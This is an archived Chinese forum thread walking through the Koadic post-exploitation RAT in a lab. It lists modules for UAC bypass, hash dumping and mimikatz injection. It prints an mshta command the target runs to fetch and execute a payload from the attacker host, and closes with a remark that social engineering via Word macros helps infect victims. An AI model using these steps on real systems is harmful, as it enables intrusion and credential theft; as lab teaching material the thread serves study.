@@ -1,0 +1,304 @@
+<!doctype html><html lang="zh-CN"><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1">
+<meta name="referrer" content="no-referrer"><meta http-equiv="Content-Security-Policy" content="default-src 'none'; img-src 'self' file:; style-src 'self' 'unsafe-inline'; script-src 'self'; base-uri 'none'; form-action 'self' file:">
+<title>后渗透工具Koadic · ParrotSec 中文社区</title><link rel="icon" href="../../../uploads/default/original/1X/eb84ebb9b07176c8f852466e6c8b17a1e4495f96.png"><link rel="stylesheet" href="../../../style.css"><script src="../../../base.js"></script>
+</head><body><svg xmlns="http://www.w3.org/2000/svg" style="display:none">
+<symbol id="search" viewBox="0 0 24 24"><circle cx="10" cy="10" r="7.6"/><path d="m16 16 6 6"/></symbol>
+<symbol id="sun" viewBox="0 0 24 24"><circle cx="12" cy="12" r="5"/><path d="M12 1v3m0 16v3M1 12h3m16 0h3M4 4l2 2m12 12 2 2M4 20l2-2M18 6l2-2"/></symbol>
+<symbol id="moon" viewBox="0 0 24 24"><path d="M21 14.5A9.7 9.7 0 0 1 9.5 3 9.5 9.5 0 1 0 21 14.5Z"/></symbol>
+<symbol id="heart" viewBox="0 0 24 24"><path d="M12 21S2 14.6 2 8a5.4 5.4 0 0 1 10-2 5.4 5.4 0 0 1 10 2c0 6.6-10 13-10 13Z"/></symbol>
+<symbol id="reply" viewBox="0 0 24 24"><path d="M5 17a8 8 0 0 1-3-6c0-5 4-8 10-8s10 3.5 10 8-4 8-10 8q-1.5 0-3-.4L4 21Z"/></symbol>
+<symbol id="shuffle" viewBox="0 0 24 24"><path d="M2 5h3c6 0 7 14 13 14h4m-3-3 3 3-3 3M2 19h3c6 0 7-14 13-14h4m-3-3 3 3-3 3"/></symbol></svg><header class="top"><div class="wrap bar"><a class="brand" href="../../../archive.html"><img src="../../../uploads/default/original/1X/505ecd3c18e525c1e7c4433f0c0c98382d1ba53a.png" alt="">ParrotSec<span>中文社区</span></a>
+<form role="search" action="../../../archive.html"><svg aria-hidden="true"><use href="#search"/></svg><input name="q" type="search" aria-label="搜索主题、回复或作者" placeholder="搜索主题、回复或作者" autocomplete="off"></form><button class="mode" aria-label="切换到浅色"><svg aria-hidden="true"><use href="#sun"/></svg></button></div></header><main class="wrap thread"><nav class="crumbs"><a href="../../../archive.html">← 全部主题</a> / <a href="../../../archive.html?cat=7"><i class="dot" style="background:#6694ec"></i>渗透测试相关</a></nav><h1>后渗透工具Koadic</h1>
+<div class="summary">2018-02-01　·　3 条回复　·　2,988 次浏览</div><article id="p1" class="post"><div class="posthead"><img loading="lazy" class="av" src="../../../uploads/default/original/2X/6/61b6fd75312f5e131b51c4488bd0a8d6b4699a7e.jpeg" alt=""><a class="author" href="../../../archive.html?author=StarkChristmas">StarkChristmas</a><time class="stamp">2018-02-01 01:35</time><a href="#p1" class="number">#1</a></div><div class="text"><h2>Koadic项目主页</h2>
+<p></p><aside class="onebox">
+<header>
+
+<a href="https://github.com/zerosum0x0/koadic" rel="noopener noreferrer nofollow ugc">GitHub</a>
+</header>
+<article>
+
+<h3><a href="https://github.com/zerosum0x0/koadic" rel="noopener noreferrer nofollow ugc">zerosum0x0/koadic</a></h3>
+<p>Koadic C3 COM Command &amp; Control - JScript RAT. Contribute to zerosum0x0/koadic development by creating an account on GitHub.</p>
+</article>
+
+<div></div>
+</aside>
+<br>
+<p></p><div class=""><a class="photo" href="../../../uploads/default/original/1X/12e9510f428ce003f4391eb9db24cbe0d893e0e6.png" title="3" rel="noopener noreferrer nofollow ugc"><img alt="3" loading="lazy" src="../../../uploads/default/original/1X/12e9510f428ce003f4391eb9db24cbe0d893e0e6.png" width="632"></a></div>
+<h3>介绍</h3>
+<p>Koadic或COM命令与控制，是一个Windows后挖掘rootkit类似于其他渗透测试工具，如Meterpreter和Powershell帝国。主要区别在于，Koadic使用Windows Script Host（又名JScript / VBScript）来执行其大部分操作，在核心中具有兼容性，可以支持Windows 2000的默认安装，并且无需任何Service Pack（甚至可能包括NT4的版本）通过Windows 10。<br>
+有可能从0级到另外级的内存完全在内存中提供有效载荷，还可以使用SSL和TLS（取决于受害者操作系统启用的内容）的加密安全通信。<br>
+Koadic也试图兼容Python 2和Python 3。</p>
+<h3>用法</h3>
+<pre><code>COMMAND     DESCRIPTION    命令    描述
+———   ————-
+load        reloads all modules  //显示
+info        shows the current module options//显示当前模块选项。
+use         switch to a different module//切换到不同的模块
+set         sets a variable for the current module//为当前模块设置一个变量
+jobs        shows info about jobs//显示有关工作的信息
+help        displays help info for a command//获取一个cmdshell
+cmdshell    command shell to interact with a zombie// 命令 shell 与僵尸交互
+kill        shows info about jobs//显示有关工作的信息
+listeners   shows info about stagers//显示信息的传输器载荷
+exit        exits the program//退出
+zombies     lists hooked targets//显示所有僵尸会话
+run         runs the current module//运行，和exploit一个样
+verbose     exits the program//退出程序
+</code></pre>
+<h3>Stagers</h3>
+<p>Stagers是在你攻击机上生成的payload的种类</p>
+<div class="">
+<table>
+<thead>
+<tr>
+<th>Module</th>
+<th>Description</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>stager/js/mshta</td>
+<td>serves payloads in memory using MSHTA.exe HTML Applications</td>
+</tr>
+<tr>
+<td>stager/js/regsvr</td>
+<td>serves payloads in memory using regsvr32.exe COM+ scriptlets</td>
+</tr>
+<tr>
+<td>stager/js/rundll32_js</td>
+<td>serves payloads in memory using rundll32.exe</td>
+</tr>
+<tr>
+<td>stager/js/disk</td>
+<td>serves payloads using files on disk</td>
+</tr>
+</tbody>
+</table>
+</div><h3>-Implants</h3>
+<div class="">
+<table>
+<thead>
+<tr>
+<th>Module</th>
+<th>Description</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>—</td>
+<td>—</td>
+</tr>
+<tr>
+<td>implant/elevate/bypassuac_sdclt</td>
+<td>Uses enigma0x3’s sdclt.exe exploit to bypass UAC on Windows 10.</td>
+</tr>
+<tr>
+<td>implant/fun/zombie</td>
+<td>Maxes volume and opens The Cranberries YouTube in a hidden window.</td>
+</tr>
+<tr>
+<td>implant/fun/voice</td>
+<td>Plays a message over text-to-speech.</td>
+</tr>
+<tr>
+<td>implant/gather/clipboard</td>
+<td>Retrieves the current content of the user clipboard.</td>
+</tr>
+<tr>
+<td>implant/gather/hashdump_sam</td>
+<td>Retrieves hashed passwords from the SAM hive.</td>
+</tr>
+<tr>
+<td>implant/gather/hashdump_dc</td>
+<td>Domain controller hashes from the NTDS.dit file.</td>
+</tr>
+<tr>
+<td>implant/inject/mimikatz_dynwrapx</td>
+<td>Injects a reflective-loaded DLL to run powerkatz.dll (using Dynamic Wrapper X).</td>
+</tr>
+<tr>
+<td>implant/inject/mimikatz_dotnet2js</td>
+<td>Injects a reflective-loaded DLL to run powerkatz.dll (<span class="">@tirannido</span> DotNetToJS).</td>
+</tr>
+<tr>
+<td>implant/inject/shellcode_excel</td>
+<td>Runs arbitrary shellcode payload (if Excel is installed).</td>
+</tr>
+<tr>
+<td>implant/manage/enable_rdesktop</td>
+<td>Enables remote desktop on the target.</td>
+</tr>
+<tr>
+<td>implant/manage/exec_cmd</td>
+<td>Run an arbitrary command on the target, and optionally receive the output.</td>
+</tr>
+<tr>
+<td>implant/pivot/stage_wmi</td>
+<td>Hook a zombie on another machine using WMI.</td>
+</tr>
+<tr>
+<td>implant/pivot/exec_psexec</td>
+<td>Run a command on another machine using psexec from sysinternals.</td>
+</tr>
+<tr>
+<td>implant/scan/tcp</td>
+<td>Uses HTTP to scan open TCP ports on the target zombie LAN.</td>
+</tr>
+<tr>
+<td>implant/utils/download_file</td>
+<td>Downloads a file from the target zombie.</td>
+</tr>
+<tr>
+<td>implant/utils/upload_file</td>
+<td>Uploads a file from the listening server to the target zombies.</td>
+</tr>
+</tbody>
+</table>
+</div><h3>安装与实例</h3>
+<pre><code>攻击机（192.168.145.129）
+靶机Win7旗舰版（192.168.145.130）
+</code></pre>
+<pre><code>git clone https://github.com/zerosum0x0/koadic.git
+</code></pre>
+<p><a class="photo" href="../../../uploads/default/original/1X/66006951091dabac428a2ed55882792a39841608.jpg" rel="noopener noreferrer nofollow ugc"><img alt="1" loading="lazy" src="../../../uploads/default/original/1X/66006951091dabac428a2ed55882792a39841608.jpg" width="660"></a></p>
+<pre><code>cd koadic
+</code></pre>
+<pre><code>pip install -r requirements.txt
+</code></pre>
+<p></p><div class=""><a class="photo" href="../../../uploads/default/original/1X/ceefed41c0949fc8faece04ba4f1e81533f02125.png" title="2" rel="noopener noreferrer nofollow ugc"><img alt="2" loading="lazy" src="../../../uploads/default/original/1X/ceefed41c0949fc8faece04ba4f1e81533f02125.png" width="628"></a></div>
+<pre><code>./koadic
+</code></pre>
+<p></p><div class=""><a class="photo" href="../../../uploads/default/original/1X/12e9510f428ce003f4391eb9db24cbe0d893e0e6.png" title="3" rel="noopener noreferrer nofollow ugc"><img alt="3" loading="lazy" src="../../../uploads/default/original/1X/12e9510f428ce003f4391eb9db24cbe0d893e0e6.png" width="632"></a></div>
+<pre><code>set LHOST 192.168.145.129
+</code></pre>
+<pre><code>set LPORT 6666
+</code></pre>
+<pre><code>info
+</code></pre>
+<p></p><div class=""><a class="photo" href="../../../uploads/default/original/1X/5c25cfb3e98dc3ca57de15e5205110ab7628c912.jpg" title="5" rel="noopener noreferrer nofollow ugc"><img alt="5" loading="lazy" src="../../../uploads/default/original/1X/5c25cfb3e98dc3ca57de15e5205110ab7628c912.jpg" width="665"></a></div><br>
+执行到这 可能会出现这个问题<a href="http://blog.csdn.net/qq_20125305/article/details/44562901" rel="noopener noreferrer nofollow ugc">UnicodeDecodeError: ‘ascii’ codec can’t decode byte 0xe5 in position 108: ordinal not in ran</a>
+<pre><code>run
+</code></pre>
+<pre><code>[+] Spawned a stager at http://192.168.145.129:6666/DDEUV
+[!] Avoid manually editing this URL!!!
+[&gt;] mshta http://192.168.145.129:6666/DDEUV
+
+</code></pre>
+<p>在靶机执行</p>
+<pre><code>mshta http://192.168.145.129:6666/DDEUV
+</code></pre>
+<p></p><div class=""><a class="photo" href="../../../uploads/default/original/1X/02bd158060419a92144f7a6c385da940a4ce33a7.png" title="7" rel="noopener noreferrer nofollow ugc"><img alt="7" loading="lazy" src="../../../uploads/default/original/1X/02bd158060419a92144f7a6c385da940a4ce33a7.png" width="663"></a></div><br>
+执行完以后可以看到靶机已经上线了<br>
+<a class="photo" href="../../../uploads/default/original/1X/514f87cfd6853a6d8716e72378bbd21a817539f7.png" rel="noopener noreferrer nofollow ugc"><img alt="10" loading="lazy" src="../../../uploads/default/original/1X/514f87cfd6853a6d8716e72378bbd21a817539f7.png" width="659"></a>
+<p><a class="photo" href="../../../uploads/default/original/1X/18aa50c6af4f5dede4a81a3a72d12805965d8af8.jpg" rel="noopener noreferrer nofollow ugc"><img alt="11" loading="lazy" src="../../../uploads/default/original/1X/18aa50c6af4f5dede4a81a3a72d12805965d8af8.jpg" width="646"></a><br>
+但是现在没有权限 并不能继续搞事情  所以接着就要bypass了<br>
+<a class="photo" href="../../../uploads/default/original/1X/a7bc5af388abe250efbc3fd0f6ad9f35d65e3e67.png" rel="noopener noreferrer nofollow ugc"><img alt="12" loading="lazy" src="../../../uploads/default/original/1X/a7bc5af388abe250efbc3fd0f6ad9f35d65e3e67.png" width="656"></a><br>
+这里我选eventvwr 其实这两个都可以  不过要注意有时候第一个会打开事件查看器</p>
+<p>同样的 设置好参数就可以了<br>
+<a class="photo" href="../../../uploads/default/original/1X/a34c198196035944752b24aba866d97b62f97fc8.jpg" rel="noopener noreferrer nofollow ugc"><img alt="13" loading="lazy" src="../../../uploads/default/original/1X/a34c198196035944752b24aba866d97b62f97fc8.jpg" width="658"></a><br>
+</p><div class=""><a class="photo" href="../../../uploads/default/original/1X/b7464a51e87327e8f9f65a1a71f3412f0e7ea63a.png" title="14" rel="noopener noreferrer nofollow ugc"><img alt="14" loading="lazy" src="../../../uploads/default/original/1X/b7464a51e87327e8f9f65a1a71f3412f0e7ea63a.png" width="565"></a></div><br>
+接下来 我们试着把一张图片上传到靶机中<br>
+<div class=""><a class="photo" href="../../../uploads/default/original/1X/21e50da39487b39cc378ea4bfd65cf0632e1f3ae.png" title="15" rel="noopener noreferrer nofollow ugc"><img alt="15" loading="lazy" src="../../../uploads/default/original/1X/21e50da39487b39cc378ea4bfd65cf0632e1f3ae.png" width="649"></a></div><br>
+<div class=""><a class="photo" href="../../../uploads/default/original/1X/68f29cb99cc85ac525e83d8520864327179448c3.jpg" title="16" rel="noopener noreferrer nofollow ugc"><img alt="16" loading="lazy" src="../../../uploads/default/original/1X/68f29cb99cc85ac525e83d8520864327179448c3.jpg" width="690"></a></div>
+<h3>心得</h3>
+<p>这个远控不仅可以通过TLS/SSL加密，在后台静默运行也会使攻击更加透明。模块从bypass，哈希和密码的收集以及注入和上传下载文件<br>
+对于使用的场景 通过社工更能发挥这个工具的威力 通过IE和word宏比起cmd命令也更容易让人“中招”。</p></div><div class="actions"><span><svg aria-hidden="true"><use href="#heart"/></svg>4</span></div></article><article id="p2" class="post"><div class="posthead"><img loading="lazy" class="av" src="../../../uploads/default/original/1X/6acce86d65977cbbdea477b907e96f59d7641bc0.png" alt=""><a class="author" href="../../../archive.html?author=Akira">Akira</a><time class="stamp">2018-02-02 15:07</time><a href="#p2" class="number">#2</a></div><div class="text"><p>拿到shell之后这个工具提供维持访问的功能吗？</p></div><div class="actions"><span><svg aria-hidden="true"><use href="#heart"/></svg>0</span></div></article><article id="p3" class="post"><div class="posthead"><img loading="lazy" class="av" src="../../../uploads/default/original/1X/6acce86d65977cbbdea477b907e96f59d7641bc0.png" alt=""><a class="author" href="../../../archive.html?author=Akira">Akira</a><time class="stamp">2018-02-02 15:09</time><a href="#p3" class="number">#3</a></div><div class="text"><div class="">
+<table>
+<thead>
+<tr>
+<th>Module</th>
+<th>Description</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>implant/elevate/bypassuac_eventvwr</td>
+<td>Uses enigma0x3’s eventvwr.exe exploit to bypass UAC on Windows 7, 8, and 10.<strong>使用enigma0x3的eventvwr.exe漏洞绕过UAC的Windows 7, 8，和10。</strong>
+</td>
+</tr>
+<tr>
+<td>implant/elevate/bypassuac_sdclt</td>
+<td>Uses enigma0x3’s sdclt.exe exploit to bypass UAC on Windows 10.<strong>使用enigma0x3的sdclt.exe漏洞绕过UAC的Windows 10。</strong>
+</td>
+</tr>
+<tr>
+<td>implant/fun/zombie</td>
+<td>Maxes volume and opens The Cranberries YouTube in a hidden window.<strong>长量和隐藏的窗口打开小红莓YouTube。</strong>
+</td>
+</tr>
+<tr>
+<td>implant/fun/voice</td>
+<td>Plays a message over text-to-speech.<strong>在文本到语音之间传递信息。</strong>
+</td>
+</tr>
+<tr>
+<td>implant/gather/clipboard</td>
+<td>Retrieves the current content of the user clipboard.<strong>检索用户剪贴板的当前内容。</strong>
+</td>
+</tr>
+<tr>
+<td>implant/gather/hashdump_sam</td>
+<td>Retrieves hashed passwords from the SAM hive.<strong>从SAM hive检索密码。</strong>
+</td>
+</tr>
+<tr>
+<td>implant/gather/hashdump_dc</td>
+<td>Domain controller hashes from the NTDS.dit file.<strong>域控制器hashes从NTDS。说文件。</strong>
+</td>
+</tr>
+<tr>
+<td>implant/inject/mimikatz_dynwrapx</td>
+<td>Injects a reflective-loaded DLL to run powerkatz.dll (using Dynamic Wrapper X).<strong>注入一个反射加载的DLL来运行powerkatz。dll(使用动态包装器X)。</strong>
+</td>
+</tr>
+<tr>
+<td>implant/inject/mimikatz_dotnet2js</td>
+<td>Injects a reflective-loaded DLL to run powerkatz.dll (<span class="">@tirannido</span> DotNetToJS).<strong>注入一个反射加载的DLL来运行powerkatz。dll(<span class="">@tirannido</span> DotNetToJS)。</strong>
+</td>
+</tr>
+<tr>
+<td>implant/inject/shellcode_excel</td>
+<td>Runs arbitrary shellcode payload (if Excel is installed).<strong>运行任意的shell代码有效负载(如果已经安装了Excel)。</strong>
+</td>
+</tr>
+<tr>
+<td>implant/manage/enable_rdesktop</td>
+<td>Enables remote desktop on the target.<strong>在目标上启用远程桌面。</strong>
+</td>
+</tr>
+<tr>
+<td>implant/manage/exec_cmd</td>
+<td>Run an arbitrary command on the target, and optionally receive the output.<strong>在目标上运行任意命令，并可选地接收输出。</strong>
+</td>
+</tr>
+<tr>
+<td>implant/pivot/stage_wmi</td>
+<td>Hook a zombie on another machine using WMI.<strong>用WMI把僵尸挂在另一台机器上。</strong>
+</td>
+</tr>
+<tr>
+<td>implant/pivot/exec_psexec</td>
+<td>Run a command on another machine using psexec from sysinternals.<strong>使用sysinternals中的psexec在另一台机器上运行一个命令。</strong>
+</td>
+</tr>
+<tr>
+<td>implant/scan/tcp</td>
+<td>Uses HTTP to scan open TCP ports on the target zombie LAN.<strong>使用HTTP扫描目标僵尸网络上的TCP端口。</strong>
+</td>
+</tr>
+<tr>
+<td>implant/utils/download_file</td>
+<td>Downloads a file from the target zombie.<strong>从目标僵尸下载一个文件</strong>
+</td>
+</tr>
+<tr>
+<td>implant/utils/upload_file</td>
+<td>Uploads a file from the listening server to the target zombies.<strong>上传一个从监听服务器到目标僵尸的文件</strong>
+</td>
+</tr>
+</tbody>
+</table>
+</div></div><div class="actions"><span><svg aria-hidden="true"><use href="#heart"/></svg>1</span></div></article><article id="p4" class="post"><div class="posthead"><img loading="lazy" class="av" src="../../../uploads/default/original/2X/6/61b6fd75312f5e131b51c4488bd0a8d6b4699a7e.jpeg" alt=""><a class="author" href="../../../archive.html?author=StarkChristmas">StarkChristmas</a><time class="stamp">2018-02-02 15:19</time><a href="#p4" class="number">#4</a></div><div class="text"><p>不支持吧 倒没发现这个</p></div><div class="actions"><span><svg aria-hidden="true"><use href="#heart"/></svg>0</span><a class="navlink" href="#p3">↩ 回复 #3</a></div></article>
+<nav class="prevnext"><a href="../../../archive.html?cat=7">← 返回板块</a><a href="#p1">回到首帖 ↑</a></nav></main>
+<dialog aria-label="查看原图"><img alt=""><a target="_blank" rel="noopener">打开原图 ↗</a><button>关闭</button></dialog><footer class="wrap foot"><a href="../../../index.html">parrotsec-cn.org　·　2017 — 2026</a><a href="../../../all.html">主题总目</a><a href="https://github.com/ParrotSec-CN" rel="noopener noreferrer">GitHub ↗</a></footer></body></html>
